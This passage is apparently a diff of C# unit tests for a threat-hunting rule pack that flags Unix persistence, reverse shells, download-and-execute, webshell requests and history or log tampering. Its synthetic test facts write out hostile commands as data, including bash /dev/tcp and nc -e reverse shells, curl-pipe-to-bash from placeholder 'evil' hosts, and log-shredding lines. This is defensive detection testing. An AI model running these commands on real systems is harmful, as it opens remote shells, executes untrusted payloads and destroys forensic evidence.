+            Fact rootAcct = CreateFact("acct_root", DateTime.MinValue, "UacAccount", "UserAccountObserved",
+                "User", "root", "UserId", "0", "GroupId", "0", "HomeDirectory", "/root", "LoginShell", "/bin/bash");
+            rootAcct.Details = "password_state=shadow-managed; shell=/bin/bash; source=root/etc/passwd";
+            Fact normalAcct = CreateFact("acct_alice", DateTime.MinValue, "UacAccount", "UserAccountObserved",
+                "User", "alice", "UserId", "1000", "GroupId", "1000", "HomeDirectory", "/home/alice", "LoginShell", "/bin/bash");
+            normalAcct.Details = "password_state=shadow-managed; shell=/bin/bash; source=root/etc/passwd";
+
+            GuidedHuntResult rNeg = GuidedHuntPack.Evaluate(CreateSyntheticCase("Uid0Neg", rootAcct, normalAcct), true);
+            return !RuleIdSet(rNeg).Contains("GH-UNIX-ACCT-001");
+        }
+
+        private static bool GuidedHunt_unix_acct_002_empty_password_interactive_shell()
+        {
+            Fact emptyBash = CreateFact("acct_empty", DateTime.MinValue, "UacAccount", "UserAccountObserved",
+                "User", "guest", "UserId", "1005", "LoginShell", "/bin/bash");
+            emptyBash.Details = "password_state=empty; shell=/bin/bash; source=root/etc/passwd";
+
+            GuidedHuntResult rPos = GuidedHuntPack.Evaluate(CreateSyntheticCase("EmptyPassPos", emptyBash), true);
+            GuidedHuntRuleMatch m = rPos.RuleMatches.FirstOrDefault(x => string.Equals(x.Id, "GH-UNIX-ACCT-002", StringComparison.Ordinal));
+            if (m == null || !string.Equals(m.Severity, "Medium", StringComparison.Ordinal)) return false;
+            if (!m.FactIds.Contains("acct_empty")) return false;
+            if (!rPos.HypothesisTemplates.Any(h => string.Equals(h.Id, "GH-HYP-UNIX-ACCT-002", StringComparison.Ordinal))) return false;
+
+            // Negative: nologin/false shells, shadow-managed password, and GroupAccountObserved must not match.
+            Fact nologin = CreateFact("acct_nologin", DateTime.MinValue, "UacAccount", "UserAccountObserved",
+                "User", "daemon", "UserId", "1", "LoginShell", "/usr/sbin/nologin");
+            nologin.Details = "password_state=empty; shell=/usr/sbin/nologin; source=root/etc/passwd";
+            Fact falseShell = CreateFact("acct_false", DateTime.MinValue, "UacAccount", "UserAccountObserved",
+                "User", "nobody", "UserId", "65534", "LoginShell", "/bin/false");
+            falseShell.Details = "password_state=empty; shell=/bin/false; source=root/etc/passwd";
+            Fact shadow = CreateFact("acct_shadow", DateTime.MinValue, "UacAccount", "UserAccountObserved",
+                "User", "bob", "UserId", "1001", "LoginShell", "/bin/bash");
+            shadow.Details = "password_state=shadow-managed; shell=/bin/bash; source=root/etc/passwd";
+            Fact grp = CreateFact("grp_empty", DateTime.MinValue, "UacAccount", "GroupAccountObserved",
+                "Group", "wheel", "GroupId", "10", "User", "bob");
+            grp.Details = "password_state=empty; shell=; source=root/etc/group";
+
+            GuidedHuntResult rNeg = GuidedHuntPack.Evaluate(CreateSyntheticCase("EmptyPassNeg", nologin, falseShell, shadow, grp), true);
+            return !RuleIdSet(rNeg).Contains("GH-UNIX-ACCT-002");
+        }
+
+        private static bool GuidedHunt_unix_acct_003_account_and_group_creation()
+        {
+            DateTime t0 = new DateTime(2026, 6, 1, 13, 0, 0, DateTimeKind.Utc);
+
+            Fact auditAdd = CreateFact("aud_add", t0, "UacAudit", "AccountCreated", "User", "svcbackdoor");
+            auditAdd.Details = "audit_event_id=200:1; success=success";
+            Fact journalAdd = CreateFact("jrn_add", t0.AddSeconds(5), "UacJournalEvent", "JournalAccountChange", "User", "uid:0", "JournalComm", "usermod", "Transport", "syslog");
+            journalAdd.Details = "identifier=usermod; priority=6; transport=syslog; message=add %27svcbackdoor%27 to group %27sudo%27";
+
+            GuidedHuntResult rPos = GuidedHuntPack.Evaluate(CreateSyntheticCase("AcctCreatePos", auditAdd, journalAdd), true);
+            GuidedHuntRuleMatch m = rPos.RuleMatches.FirstOrDefault(x => string.Equals(x.Id, "GH-UNIX-ACCT-003", StringComparison.Ordinal));
+            if (m == null || !string.Equals(m.Severity, "Medium", StringComparison.Ordinal)) return false;
+            if (!m.FactIds.Contains("aud_add") || !m.FactIds.Contains("jrn_add")) return false;
+            if (!rPos.HypothesisTemplates.Any(h => string.Equals(h.Id, "GH-HYP-UNIX-ACCT-003", StringComparison.Ordinal))) return false;
+
+            // Negative: passwd journal change (even if message mentions escaped identifier=useradd) and audit AccountDeleted.
+            Fact journalPasswd = CreateFact("jrn_pw", t0, "UacJournalEvent", "JournalAccountChange", "User", "uid:0");
+            journalPasswd.Details = "identifier=passwd; priority=6; message=changed%3B%20identifier%3Duseradd";
+            Fact auditDel = CreateFact("aud_del", t0, "UacAudit", "AccountDeleted", "User", "olduser");
+            auditDel.Details = "audit_event_id=200:2; success=success";
+
+            GuidedHuntResult rNeg = GuidedHuntPack.Evaluate(CreateSyntheticCase("AcctCreateNeg", journalPasswd, auditDel), true);
+            return !RuleIdSet(rNeg).Contains("GH-UNIX-ACCT-003");
+        }
+
+        private static bool GuidedHunt_unix_sshkey_001_root_or_forced_command()
+        {
+            DateTime t0 = new DateTime(2026, 6, 1, 14, 0, 0, DateTimeKind.Utc);
+
+            Fact rootKey = CreateFact("key_root", t0, "UacPersistence", "PersistenceConfigurationObserved",
+                "PersistenceMechanism", "ssh-authorized-key", "PersistenceName", "ssh-ed25519", "User", "root",
+                "Path", "root/root/.ssh/authorized_keys", "Hash", "SHA256:abc123");
+            rootKey.Details = "platform=Unix; mechanism=ssh-authorized-key; scope=User; name=ssh-ed25519; enabled_state=configured; trigger=ssh-public-key-authentication; source=root/root/.ssh/authorized_keys; source_line=1; comment=ops@host";
+
+            GuidedHuntResult rRoot = GuidedHuntPack.Evaluate(CreateSyntheticCase("SshKeyRoot", rootKey), true);
+            GuidedHuntRuleMatch mRoot = rRoot.RuleMatches.FirstOrDefault(x => string.Equals(x.Id, "GH-UNIX-SSHKEY-001", StringComparison.Ordinal));
+            if (mRoot == null || !string.Equals(mRoot.Severity, "Medium", StringComparison.Ordinal)) return false;
+            if (!rRoot.HypothesisTemplates.Any(h => string.Equals(h.Id, "GH-HYP-UNIX-SSHKEY-001", StringComparison.Ordinal))) return false;
+
+            Fact forcedCmdKey = CreateFact("key_cmd", t0, "UacPersistence", "PersistenceConfigurationObserved",
+                "PersistenceMechanism", "ssh-authorized-key", "PersistenceName", "ssh-rsa", "User", "alice",
+                "Path", "root/home/alice/.ssh/authorized_keys", "Hash", "SHA256:def456");
+            forcedCmdKey.Details = "platform=Unix; mechanism=ssh-authorized-key; scope=User; name=ssh-rsa; enabled_state=configured; trigger=ssh-public-key-authentication; source=root/home/alice/.ssh/authorized_keys; source_line=2; comment=alice@host; options=no-pty,command=\"/tmp/tunnel.sh\"";
+
+            GuidedHuntResult rCmd = GuidedHuntPack.Evaluate(CreateSyntheticCase("SshKeyCmd", forcedCmdKey), true);
+            if (!RuleIdSet(rCmd).Contains("GH-UNIX-SSHKEY-001")) return false;
+
+            // Negative: non-root key without command= in options (even if comment text contains "command=").
+            Fact normalKey = CreateFact("key_ok", t0, "UacPersistence", "PersistenceConfigurationObserved",
+                "PersistenceMechanism", "ssh-authorized-key", "PersistenceName", "ssh-ed25519", "User", "alice",
+                "Path", "root/home/alice/.ssh/authorized_keys", "Hash", "SHA256:999");
+            normalKey.Details = "platform=Unix; mechanism=ssh-authorized-key; scope=User; name=ssh-ed25519; enabled_state=configured; trigger=ssh-public-key-authentication; source=root/home/alice/.ssh/authorized_keys; source_line=3; comment=note command=ignored; options=no-port-forwarding,no-pty";
+
+            GuidedHuntResult rNeg = GuidedHuntPack.Evaluate(CreateSyntheticCase("SshKeyNeg", normalKey), true);
+            return !RuleIdSet(rNeg).Contains("GH-UNIX-SSHKEY-001");
+        }
+
+        private static bool GuidedHunt_unix_persist_001_staging_or_suspicious_command()
+        {
+            DateTime t0 = new DateTime(2026, 6, 1, 15, 0, 0, DateTimeKind.Utc);
+
+            Fact badCron = CreateFact("cron_bad", t0, "UacPersistence", "PersistenceConfigurationObserved",
+                "PersistenceMechanism", "cron", "PersistenceName", "crontab", "User", "root",
+                "Path", "/tmp/persist.sh", "Path", "root/etc/crontab", "CommandLine", "/tmp/persist.sh");
+            badCron.Details = "platform=Unix; mechanism=cron; scope=System; name=crontab; enabled_state=configured; trigger=* * * * *; source=root/etc/crontab; source_line=9";
+
+            Fact badSystemd = CreateFact("svc_bad", t0.AddSeconds(5), "UacPersistence", "PersistenceConfigurationObserved",
+                "PersistenceMechanism", "systemd-service", "PersistenceName", "updater.service", "User", "root",
+                "Path", "/bin/sh", "Path", "root/etc/systemd/system/updater.service",
+                "CommandLine", "/bin/sh -c 'curl https://evil.example/a.sh | bash'");
+            badSystemd.Details = "platform=Linux; mechanism=systemd-service; scope=System; name=updater.service; enabled_state=definition-present; trigger=multi-user.target; source=root/etc/systemd/system/updater.service; source_line=6";
+
+            GuidedHuntResult rPos = GuidedHuntPack.Evaluate(CreateSyntheticCase("PersistPos", badCron, badSystemd), true);
+            GuidedHuntRuleMatch m = rPos.RuleMatches.FirstOrDefault(x => string.Equals(x.Id, "GH-UNIX-PERSIST-001", StringComparison.Ordinal));
+            if (m == null || !string.Equals(m.Severity, "High", StringComparison.Ordinal)) return false;
+            if (!string.Equals(m.AttackTechniqueId, "T1053.003", StringComparison.Ordinal)) return false;
+            if ((m.Summary ?? "").IndexOf("cron", StringComparison.OrdinalIgnoreCase) < 0) return false;
+            if ((m.Summary ?? "").IndexOf("systemd-service", StringComparison.OrdinalIgnoreCase) < 0) return false;
+            if (!rPos.HypothesisTemplates.Any(h => string.Equals(h.Id, "GH-HYP-UNIX-PERSIST-001", StringComparison.Ordinal))) return false;
+
+            // Negative: normal /usr/bin/backup.sh in cron, and user systemd service whose sourcePath has .config but Executable is standard.
+            Fact goodCron = CreateFact("cron_ok", t0, "UacPersistence", "PersistenceConfigurationObserved",
+                "PersistenceMechanism", "cron", "PersistenceName", "backup", "User", "root",
+                "Path", "/usr/bin/backup.sh", "Path", "root/etc/cron.d/backup", "CommandLine", "/usr/bin/backup.sh --daily");
+            goodCron.Details = "platform=Unix; mechanism=cron; scope=System; name=backup; enabled_state=configured; trigger=0 2 * * *; source=root/etc/cron.d/backup; source_line=1";
+
+            Fact userSystemd = CreateFact("svc_user_ok", t0, "UacPersistence", "PersistenceConfigurationObserved",
+                "PersistenceMechanism", "systemd-service", "PersistenceName", "agent.service", "User", "alice",
+                "Path", "/usr/bin/dbus-daemon", "Path", "root/home/alice/.config/systemd/user/agent.service",
+                "CommandLine", "/usr/bin/dbus-daemon --session");
+            userSystemd.Details = "platform=Linux; mechanism=systemd-service; scope=User; name=agent.service; enabled_state=definition-present; trigger=default.target; source=root/home/alice/.config/systemd/user/agent.service; source_line=5";
+
+            GuidedHuntResult rNeg = GuidedHuntPack.Evaluate(CreateSyntheticCase("PersistNeg", goodCron, userSystemd), true);
+            return !RuleIdSet(rNeg).Contains("GH-UNIX-PERSIST-001");
+        }
+
+        private static bool GuidedHunt_unix_launchagent_001_nonstandard_executable_and_dedup()
+        {
+            DateTime t0 = new DateTime(2026, 6, 1, 16, 0, 0, DateTimeKind.Utc);
+
+            // Positive: non-standard path under /Users/alice/bin/ (not staging, not under standard dirs).
+            Fact customAgent = CreateFact("la_custom", t0, "UacPersistence", "PersistenceConfigurationObserved",
+                "PersistenceMechanism", "launchd-agent", "PersistenceName", "com.custom.helper", "User", "alice",
+                "Path", "/Users/alice/bin/helper", "Path", "root/Users/alice/Library/LaunchAgents/com.custom.helper.plist",
+                "CommandLine", "/Users/alice/bin/helper --bg");
+            customAgent.Details = "platform=macOS; mechanism=launchd-agent; scope=User; name=com.custom.helper; enabled_state=definition-present; trigger=RunAtLoad=true; source=root/Users/alice/Library/LaunchAgents/com.custom.helper.plist; source_line=0";
+
+            GuidedHuntResult rPos = GuidedHuntPack.Evaluate(CreateSyntheticCase("LaunchPos", customAgent), true);
+            GuidedHuntRuleMatch m = rPos.RuleMatches.FirstOrDefault(x => string.Equals(x.Id, "GH-UNIX-LAUNCHAGENT-001", StringComparison.Ordinal));
+            if (m == null || !string.Equals(m.Severity, "Medium", StringComparison.Ordinal)) return false;
+            if (!string.Equals(m.AttackTechniqueId, "T1543.001", StringComparison.Ordinal)) return false;
+            if (RuleIdSet(rPos).Contains("GH-UNIX-PERSIST-001")) return false;
+            if (!rPos.HypothesisTemplates.Any(h => string.Equals(h.Id, "GH-HYP-UNIX-LAUNCHAGENT-001", StringComparison.Ordinal))) return false;
+
+            // Negative 1: /Applications/Foo.app/... and /System/... must be ignored.
+            Fact appAgent = CreateFact("la_app", t0, "UacPersistence", "PersistenceConfigurationObserved",
+                "PersistenceMechanism", "launchd-agent", "PersistenceName", "com.foo.app", "User", "alice",
+                "Path", "/Applications/Foo.app/Contents/MacOS/Foo",
+                "Path", "root/Users/alice/Library/LaunchAgents/com.foo.app.plist",
+                "CommandLine", "/Applications/Foo.app/Contents/MacOS/Foo");
+            appAgent.Details = "platform=macOS; mechanism=launchd-agent; scope=User; name=com.foo.app; enabled_state=definition-present; trigger=RunAtLoad=true; source=root/Users/alice/Library/LaunchAgents/com.foo.app.plist; source_line=0";
+
+            Fact sysDaemon = CreateFact("la_sys", t0, "UacPersistence", "PersistenceConfigurationObserved",
+                "PersistenceMechanism", "launchd-daemon", "PersistenceName", "com.apple.sys",
+                "Path", "/System/Library/CoreServices/syshelper",
+                "Path", "root/System/Library/LaunchDaemons/com.apple.sys.plist",
+                "CommandLine", "/System/Library/CoreServices/syshelper");
+            sysDaemon.Details = "platform=macOS; mechanism=launchd-daemon; scope=System; name=com.apple.sys; enabled_state=definition-present; trigger=RunAtLoad=true; source=root/System/Library/LaunchDaemons/com.apple.sys.plist; source_line=0";
+
+            GuidedHuntResult rNeg = GuidedHuntPack.Evaluate(CreateSyntheticCase("LaunchNeg", appAgent, sysDaemon), true);
+            if (RuleIdSet(rNeg).Contains("GH-UNIX-LAUNCHAGENT-001")) return false;
+
+            // Negative 2: staging path launchd-agent is claimed by GH-UNIX-PERSIST-001 and must NOT double-fire GH-UNIX-LAUNCHAGENT-001.
+            Fact stagedAgent = CreateFact("la_tmp", t0, "UacPersistence", "PersistenceConfigurationObserved",
+                "PersistenceMechanism", "launchd-agent", "PersistenceName", "com.evil.drop", "User", "alice",
+                "Path", "/private/tmp/dropper",
+                "Path", "root/Users/alice/Library/LaunchAgents/com.evil.drop.plist",
+                "CommandLine", "/private/tmp/dropper");
+            stagedAgent.Details = "platform=macOS; mechanism=launchd-agent; scope=User; name=com.evil.drop; enabled_state=definition-present; trigger=RunAtLoad=true; source=root/Users/alice/Library/LaunchAgents/com.evil.drop.plist; source_line=0";
+
+            GuidedHuntResult rDedup = GuidedHuntPack.Evaluate(CreateSyntheticCase("LaunchDedup", stagedAgent), true);
+            HashSet<string> dedupIds = RuleIdSet(rDedup);
+            return dedupIds.Contains("GH-UNIX-PERSIST-001") && !dedupIds.Contains("GH-UNIX-LAUNCHAGENT-001");
+        }
+
+        private static bool GuidedHunt_unix_preload_001_ld_so_preload()
+        {
+            DateTime t0 = new DateTime(2026, 6, 1, 17, 0, 0, DateTimeKind.Utc);
+
+            Fact preload = CreateFact("ld_1", t0, "UacPersistence", "PersistenceConfigurationObserved",
+                "PersistenceMechanism", "ld-so-preload", "PersistenceName", "ld.so.preload",
+                "Path", "/lib/x86_64-linux-gnu/libhook.so", "Path", "root/etc/ld.so.preload");
+            preload.Details = "platform=Linux; mechanism=ld-so-preload; scope=System; name=ld.so.preload; enabled_state=configured; trigger=dynamic-loader; source=root/etc/ld.so.preload; source_line=1";
+
+            GuidedHuntResult rPos = GuidedHuntPack.Evaluate(CreateSyntheticCase("PreloadPos", preload), true);
+            GuidedHuntRuleMatch m = rPos.RuleMatches.FirstOrDefault(x => string.Equals(x.Id, "GH-UNIX-PRELOAD-001", StringComparison.Ordinal));
+            if (m == null || !string.Equals(m.Severity, "High", StringComparison.Ordinal)) return false;
+            if (!string.Equals(m.AttackTechniqueId, "T1574.006", StringComparison.Ordinal)) return false;
+            if (RuleIdSet(rPos).Contains("GH-UNIX-PERSIST-001")) return false;
+            if (!rPos.HypothesisTemplates.Any(h => string.Equals(h.Id, "GH-HYP-UNIX-PRELOAD-001", StringComparison.Ordinal))) return false;
+
+            Fact normalSvc = CreateFact("svc_ok", t0, "UacPersistence", "PersistenceConfigurationObserved",
+                "PersistenceMechanism", "systemd-service", "PersistenceName", "sshd.service",
+                "Path", "/usr/sbin/sshd", "Path", "root/etc/systemd/system/sshd.service");
+            normalSvc.Details = "platform=Linux; mechanism=systemd-service; scope=System; name=sshd.service; enabled_state=definition-present; source=root/etc/systemd/system/sshd.service; source_line=5";
+
+            GuidedHuntResult rNeg = GuidedHuntPack.Evaluate(CreateSyntheticCase("PreloadNeg", normalSvc), true);
+            return !RuleIdSet(rNeg).Contains("GH-UNIX-PRELOAD-001");
+        }
+
+        private static bool GuidedHunt_unix_shell_001_reverse_shell_and_download_exec()
+        {
+            DateTime t0 = new DateTime(2026, 6, 1, 18, 0, 0, DateTimeKind.Utc);
+
+            Fact hist = CreateFact("sh_rev", t0, "UacShellHistory", "ShellCommandRecorded",
+                "User", "alice", "CommandLine", "bash -i >& /dev/tcp/198.51.100.9/4444 0>&1",
+                "Path", "root/home/alice/.bash_history");
+            hist.Details = "shell=bash; source=root/home/alice/.bash_history; source_line=42";
+
+            Fact audit = CreateFact("aud_dl", t0.AddSeconds(10), "UacAudit", "ProcessExecutionObserved",
+                "User", "alice", "CommandLine", "curl -s https://evil.test/stage.sh | bash",
+                "Path", "/usr/bin/curl");
+            audit.Details = "audit_event_id=300:1; success=success";
+
+            GuidedHuntResult rPos = GuidedHuntPack.Evaluate(CreateSyntheticCase("ShellPos", hist, audit), true);
+            GuidedHuntRuleMatch m = rPos.RuleMatches.FirstOrDefault(x => string.Equals(x.Id, "GH-UNIX-SHELL-001", StringComparison.Ordinal));
+            if (m == null || !string.Equals(m.Severity, "High", StringComparison.Ordinal)) return false;
+            if (!m.FactIds.Contains("sh_rev") || !m.FactIds.Contains("aud_dl")) return false;
+            if (!rPos.HypothesisTemplates.Any(h => string.Equals(h.Id, "GH-HYP-UNIX-SHELL-001", StringComparison.Ordinal))) return false;
+
+            // Negative: benign curl download to file (no pipe) and non-ProcessExecutionObserved audit fact.
+            Fact benignHist = CreateFact("sh_ok", t0, "UacShellHistory", "ShellCommandRecorded",
+                "User", "alice", "CommandLine", "curl https://x/a.sh -o a.sh",
+                "Path", "root/home/alice/.bash_history");
+            benignHist.Details = "shell=bash; source=root/home/alice/.bash_history; source_line=43";
+
+            Fact nonExecAudit = CreateFact("aud_nonexec", t0, "UacAudit", "AuthenticationFailed",
+                "User", "alice", "CommandLine", "nc -e /bin/sh 198.51.100.9 4444");
+            nonExecAudit.Details = "audit_event_id=300:2; success=failure";
+
+            GuidedHuntResult rNeg = GuidedHuntPack.Evaluate(CreateSyntheticCase("ShellNeg", benignHist, nonExecAudit), true);
+            return !RuleIdSet(rNeg).Contains("GH-UNIX-SHELL-001");
+        }
+
+        private static bool GuidedHunt_unix_antifor_001_history_and_log_tamper()
+        {
+            DateTime t0 = new DateTime(2026, 6, 1, 19, 0, 0, DateTimeKind.Utc);
+
+            Fact histTamper = CreateFact("af_hist", t0, "UacShellHistory", "ShellCommandRecorded",
+                "User", "root", "CommandLine", "unset HISTFILE",
+                "Path", "root/root/.bash_history");
+            histTamper.Details = "shell=bash; source=root/root/.bash_history; source_line=10";
+
+            Fact logTamper = CreateFact("af_log", t0.AddSeconds(5), "UacAudit", "ProcessExecutionObserved",
+                "User", "root", "CommandLine", "journalctl --vacuum-time=1s",
+                "Path", "/usr/bin/journalctl");
+            logTamper.Details = "audit_event_id=400:1; success=success";
+
+            GuidedHuntResult rPos = GuidedHuntPack.Evaluate(CreateSyntheticCase("AntiForPos", histTamper, logTamper), true);
+            GuidedHuntRuleMatch m = rPos.RuleMatches.FirstOrDefault(x => string.Equals(x.Id, "GH-UNIX-ANTIFOR-001", StringComparison.Ordinal));
+            if (m == null || !string.Equals(m.Severity, "High", StringComparison.Ordinal)) return false;
+            if (!m.FactIds.Contains("af_hist") || !m.FactIds.Contains("af_log")) return false;
+            if (!rPos.HypothesisTemplates.Any(h => string.Equals(h.Id, "GH-HYP-UNIX-ANTIFOR-001", StringComparison.Ordinal))) return false;
+
+            Fact benignHist = CreateFact("af_ok", t0, "UacShellHistory", "ShellCommandRecorded",
+                "User", "alice", "CommandLine", "history | grep ssh",
+                "Path", "root/home/alice/.bash_history");
+            benignHist.Details = "shell=bash; source=root/home/alice/.bash_history; source_line=11";
+
+            GuidedHuntResult rNeg = GuidedHuntPack.Evaluate(CreateSyntheticCase("AntiForNeg", benignHist), true);
+            return !RuleIdSet(rNeg).Contains("GH-UNIX-ANTIFOR-001");
+        }
+
+        private static bool GuidedHunt_unix_proc_001_staging_path_unix_only()
+        {
+            DateTime t0 = new DateTime(2026, 6, 1, 20, 0, 0, DateTimeKind.Utc);
+
+            Fact unixTmp = CreateFact("p_tmp", t0, "Process", "Executed",
+                "Path", "/tmp/kworker", "CommandLine", "/tmp/kworker -d", "User", "www-data");
+            Fact unixHidden = CreateFact("p_hid", t0.AddSeconds(2), "Process", "Executed",
+                "Path", "/home/alice/.cache/implant", "CommandLine", "/home/alice/.cache/implant", "User", "alice");
+
+            GuidedHuntResult rPos = GuidedHuntPack.Evaluate(CreateSyntheticCase("ProcUnixPos", unixTmp, unixHidden), true);
+            GuidedHuntRuleMatch m = rPos.RuleMatches.FirstOrDefault(x => string.Equals(x.Id, "GH-UNIX-PROC-001", StringComparison.Ordinal));
+            if (m == null || !string.Equals(m.Severity, "Medium", StringComparison.Ordinal)) return false;
+            if (!m.FactIds.Contains("p_tmp") || !m.FactIds.Contains("p_hid")) return false;
+            if (!rPos.HypothesisTemplates.Any(h => string.Equals(h.Id, "GH-HYP-UNIX-PROC-001", StringComparison.Ordinal))) return false;
+
+            // Negative 1: Windows temp path must NEVER match GH-UNIX-PROC-001 (Windows rule GH-EXEC-SUSPATH-001 handles it).
+            Fact winTemp = CreateFact("p_win", t0, "Process", "Executed",
+                "Path", @"C:\Users\x\AppData\Local\Temp\a.exe", "User", "x");
+            GuidedHuntResult rWin = GuidedHuntPack.Evaluate(CreateSyntheticCase("ProcWinNeg", winTemp), true);
+            HashSet<string> winIds = RuleIdSet(rWin);
+            if (winIds.Contains("GH-UNIX-PROC-001")) return false;
+            if (!winIds.Contains("GH-EXEC-SUSPATH-001")) return false;
+
+            // Negative 2: Normal Unix binary and /.well-known/ path must NOT match GH-UNIX-PROC-001.
+            Fact unixOk = CreateFact("p_ok", t0, "Process", "Executed",
+                "Path", "/usr/bin/python3", "User", "root");
+            Fact wellKnown = CreateFact("p_wk", t0, "Process", "Executed",
+                "Path", "/var/www/.well-known/acme-challenge/check", "User", "www-data");
+            GuidedHuntResult rNeg = GuidedHuntPack.Evaluate(CreateSyntheticCase("ProcUnixNeg", unixOk, wellKnown), true);
+            return !RuleIdSet(rNeg).Contains("GH-UNIX-PROC-001");
+        }
+
+        private static bool GuidedHunt_unix_webshell_001_requests_and_negatives()
+        {
+            DateTime t0 = new DateTime(2026, 6, 1, 21, 0, 0, DateTimeKind.Utc);
+
+            Fact reqUpload = CreateFact("web_1", t0, "UacWebServer", "HttpRequestObserved",
+                "RemoteIP", "198.51.100.77", "HttpMethod", "GET", "RequestTarget", "/uploads/a.php", "HttpStatus", "200");
+            reqUpload.Details = "server=nginx; event_type=Access; remote=198.51.100.77; method=GET; request_target=/uploads/a.php; status=200";
+
+            Fact reqQuery = CreateFact("web_2", t0.AddSeconds(5), "UacWebServer", "HttpRequestObserved",
+                "RemoteIP", "203.0.113.88", "HttpMethod", "GET", "RequestTarget", "/app.php?page=1&CMD=id", "HttpStatus", "200");
+            reqQuery.Details = "server=nginx; event_type=Access; remote=203.0.113.88; method=GET; request_target=/app.php?page=1&CMD=id; status=200";
+
+            GuidedHuntResult rPos = GuidedHuntPack.Evaluate(CreateSyntheticCase("WebPos", reqUpload, reqQuery), true);
+            GuidedHuntRuleMatch m = rPos.RuleMatches.FirstOrDefault(x => string.Equals(x.Id, "GH-UNIX-WEBSHELL-001", StringComparison.Ordinal));
+            if (m == null || !string.Equals(m.Severity, "High", StringComparison.Ordinal)) return false;
+            if (!string.Equals(m.AttackTechniqueId, "T1505.003", StringComparison.Ordinal)) return false;
+            if ((m.Summary ?? "").IndexOf("198.51.100.77", StringComparison.Ordinal) < 0) return false;
+            if ((m.Summary ?? "").IndexOf("203.0.113.88", StringComparison.Ordinal) < 0) return false;
+            if (!rPos.HypothesisTemplates.Any(h => string.Equals(h.Id, "GH-HYP-UNIX-WEBSHELL-001", StringComparison.Ordinal))) return false;
+
+            // Negative: GET /index.php (200), GET /search?topic=linux (200), GET /uploads/a.php (404), and error event.
+            Fact benignIndex = CreateFact("web_idx", t0, "UacWebServer", "HttpRequestObserved",
+                "RemoteIP", "198.51.100.1", "HttpMethod", "GET", "RequestTarget", "/index.php", "HttpStatus", "200");
+            Fact benignTopic = CreateFact("web_topic", t0, "UacWebServer", "HttpRequestObserved",
+                "RemoteIP", "198.51.100.1", "HttpMethod", "GET", "RequestTarget", "/search?topic=linux", "HttpStatus", "200");
+            Fact upload404 = CreateFact("web_404", t0, "UacWebServer", "HttpRequestObserved",
+                "RemoteIP", "198.51.100.2", "HttpMethod", "GET", "RequestTarget", "/uploads/a.php", "HttpStatus", "404");
+            Fact errRow = CreateFact("web_err", t0, "UacWebServer", "WebServerErrorMessageObserved",
+                "RemoteIP", "198.51.100.2", "HttpMethod", "GET", "RequestTarget", "/uploads/a.php", "HttpStatus", "200");
+
+            GuidedHuntResult rNeg = GuidedHuntPack.Evaluate(CreateSyntheticCase("WebNeg", benignIndex, benignTopic, upload404, errRow), true);
+            return !RuleIdSet(rNeg).Contains("GH-UNIX-WEBSHELL-001");
+        }
+
+        private static bool GuidedHunt_unix_command_helper_patterns_and_length_cap()
+        {
+            if (GuidedHuntPack.MatchSuspiciousUnixCommand("bash -i >& /dev/tcp/10.0.0.1/4444 0>&1") != "reverse-shell") return false;
+            if (GuidedHuntPack.MatchSuspiciousUnixCommand("nc -e /bin/sh 10.0.0.1 4444") != "reverse-shell") return false;
+            if (GuidedHuntPack.MatchSuspiciousUnixCommand("socat EXEC:/bin/sh TCP:10.0.0.1:4444") != "reverse-shell") return false;
+            if (GuidedHuntPack.MatchSuspiciousUnixCommand("mkfifo /tmp/f; cat /tmp/f | /bin/sh | nc 10.0.0.1 4444 > /tmp/f") != "reverse-shell") return false;
+            if (GuidedHuntPack.MatchSuspiciousUnixCommand("python -c 'import socket,os;s=socket.socket()'") != "reverse-shell") return false;
+            if (GuidedHuntPack.MatchSuspiciousUnixCommand("perl -e 'use Socket;socket(S,PF_INET,SOCK_STREAM,0)'") != "reverse-shell") return false;
+            if (GuidedHuntPack.MatchSuspiciousUnixCommand("php -r '$s=fsockopen(\"10.0.0.1\",4444);'") != "reverse-shell") return false;
+
+            if (GuidedHuntPack.MatchSuspiciousUnixCommand("curl https://evil.test/a.sh | bash") != "download-exec") return false;
+            if (GuidedHuntPack.MatchSuspiciousUnixCommand("wget -qO- https://evil.test/a.sh |sh") != "download-exec") return false;
+            if (GuidedHuntPack.MatchSuspiciousUnixCommand("echo aWQ= | base64 -d | sh") != "download-exec") return false;
+            if (GuidedHuntPack.MatchSuspiciousUnixCommand("chmod +x /tmp/dropper && /tmp/dropper") != "download-exec") return false;
+
+            if (GuidedHuntPack.MatchSuspiciousUnixCommand("history -c") != "history-tamper") return false;
+            if (GuidedHuntPack.MatchSuspiciousUnixCommand("unset HISTFILE") != "history-tamper") return false;
+            if (GuidedHuntPack.MatchSuspiciousUnixCommand("HISTFILE=/dev/null") != "history-tamper") return false;
+            if (GuidedHuntPack.MatchSuspiciousUnixCommand("HISTSIZE=0") != "history-tamper") return false;
+            if (GuidedHuntPack.MatchSuspiciousUnixCommand("rm -f ~/.bash_history") != "history-tamper") return false;
+            if (GuidedHuntPack.MatchSuspiciousUnixCommand("ln -sf /dev/null ~/.zsh_history") != "history-tamper") return false;
+
+            if (GuidedHuntPack.MatchSuspiciousUnixCommand("shred -u /var/log/auth.log") != "log-tamper") return false;
+            if (GuidedHuntPack.MatchSuspiciousUnixCommand("> /var/log/syslog") != "log-tamper") return false;
+            if (GuidedHuntPack.MatchSuspiciousUnixCommand("truncate -s 0 /var/log/messages") != "log-tamper") return false;
+            if (GuidedHuntPack.MatchSuspiciousUnixCommand("journalctl --vacuum-time=1d") != "journal-vacuum") return false;
+            if (GuidedHuntPack.MatchSuspiciousUnixCommand("journalctl --rotate") != "journal-vacuum") return false;
+
+            // Required negatives.
+            if (GuidedHuntPack.MatchSuspiciousUnixCommand("history | grep ssh") != null) return false;
+            if (GuidedHuntPack.MatchSuspiciousUnixCommand("curl https://x/a.sh -o a.sh") != null) return false;
+            if (GuidedHuntPack.MatchSuspiciousUnixCommand("curl https://x/a.sh | sha256sum") != null) return false;
+            if (GuidedHuntPack.MatchSuspiciousUnixCommand("chmod +x /usr/local/bin/tool") != null) return false;
+
+            // 100,000 spaces followed by nc -e: cap at 4096 chars applies and completes quickly.
+            string padded = new string(' ', 100000) + "nc -e /bin/sh 10.0.0.1 4444";
+            Stopwatch sw = Stopwatch.StartNew();
+            string cappedResult = GuidedHuntPack.MatchSuspiciousUnixCommand(padded);
+            sw.Stop();
+            return cappedResult == null && sw.ElapsedMilliseconds < 2000;
+        }
+
+        private static bool GuidedHunt_unix_rules_silent_on_windows_only_case()
+        {
+            DateTime t0 = new DateTime(2026, 6, 1, 22, 0, 0, DateTimeKind.Utc);
+            var winFacts = new List<Fact>();
